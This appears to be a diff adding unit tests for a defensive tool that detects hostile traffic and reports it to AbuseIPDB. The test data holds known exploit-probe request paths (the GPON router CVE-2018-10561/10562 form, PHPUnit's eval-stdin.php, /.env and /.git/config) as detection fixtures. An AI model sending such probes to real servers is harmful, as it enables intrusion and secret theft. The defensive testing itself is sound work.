         self.assertEqual((abuse.lookup([self.IP]), abuse.work(), abuse.status()["state"]), ({}, False, "disabled"))
         self.assertEqual(self.http.calls, [])
+
+    def web(self, line, ip=IP):
+        item = parse_npm(line)
+        self.abuse.observe({**item, "ip": ip, "origin": "external", "timestamp": self.now})
+
+    def form(self):
+        (_, _, form), = self.reports()
+        return dict(parse_qsl(form.decode()))
+
+    def test_one_exploit_attempt_is_reported_with_its_cve_and_no_path(self):
+        self.web(npm_line("/GponForm/diag_Form?images/", method="POST"))
+        self.now += REPORT_DELAY; self.drain()
+        form = self.form()
+        self.assertEqual(form["categories"], "15,21,23")
+        comment = form["comment"]
+        self.assertIn("(CVE-2018-10561, CVE-2018-10562)", comment)
+        self.assertNotIn("GponForm", comment)
+        self.assertNotIn("example.test", comment)
+
+    def test_one_report_combines_everything_an_address_did_that_hour(self):
+        for path in ("/.env", "/.git/config"):
+            self.web(npm_line(path))
+        self.web(npm_line("/vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php", method="POST"))
+        self.event("ssh_failure")
+        self.now += REPORT_DELAY; self.drain()
+        form = self.form()
+        self.assertEqual(form["categories"], "15,21")
+        comment = form["comment"]
+        self.assertTrue(comment.startswith("Exploit attempt: PHPUnit"), comment)
+        self.assertIn("credential, environment or source-control files", comment)
+        self.assertEqual(self.abuse.db.execute("SELECT kind FROM reported").fetchone()[0], "web_exploit,web_secrets")
+
+    def test_syn_sweeps_and_wrong_protocols_are_port_scans_but_udp_never_is(self):
+        def flow(ip, port, protocol="tcp", **labels):
+            item = parse_flow(json.dumps({"schema": "attacks-flow-v1", "ip": ip, "port": port, "sourcePort": 1,
+                                          "protocol": protocol, **labels}), self.now)
+            self.abuse.observe({**item, "origin": "external"})
+        flow("1.0.0.1", 36676, handshake="reset", syn="raw")
+        flow("1.0.0.1", 32400, handshake="unanswered", syn="raw")
+        for _ in range(3):
+            flow("1.0.0.2", 36676, handshake="reset", syn="raw")
+        flow("1.0.0.3", 36676, handshake="data", payload="http", syn="os")
+        flow("1.0.0.4", 36676, "udp", payload="dns")
+        flow("1.0.0.5", 36676, handshake="data", payload="minecraft-status", syn="os")
+        self.now += REPORT_DELAY; self.drain()
+        sent = {form.split(b"&")[0]: form for _, _, form in self.reports()}
+        self.assertEqual(set(sent), {b"ip=1.0.0.1", b"ip=1.0.0.3"})
+        self.assertIn(b"categories=14&", sent[b"ip=1.0.0.1"])
+        self.assertIn(b"HTTP+on+a+Minecraft+server+port", sent[b"ip=1.0.0.3"])
+
+    def test_hits_from_before_rule_details_are_upgraded_in_place(self):
+        path = Path(self.dir.name) / "old.sqlite"
+        with closing(sqlite3.connect(path)) as db:
+            db.executescript("CREATE TABLE hits (ip TEXT, kind TEXT, at REAL); INSERT INTO hits VALUES ('1.0.0.1','ssh_failure',1);")
+        abuse = AbuseIPDB(path, "key", clock=lambda: self.now, opener=self.http)
+        self.addCleanup(abuse.db.close)
+        self.assertIn("detail", {row[1] for row in abuse.db.execute("PRAGMA table_info(hits)")})
 
 if __name__ == "__main__":
     unittest.main()
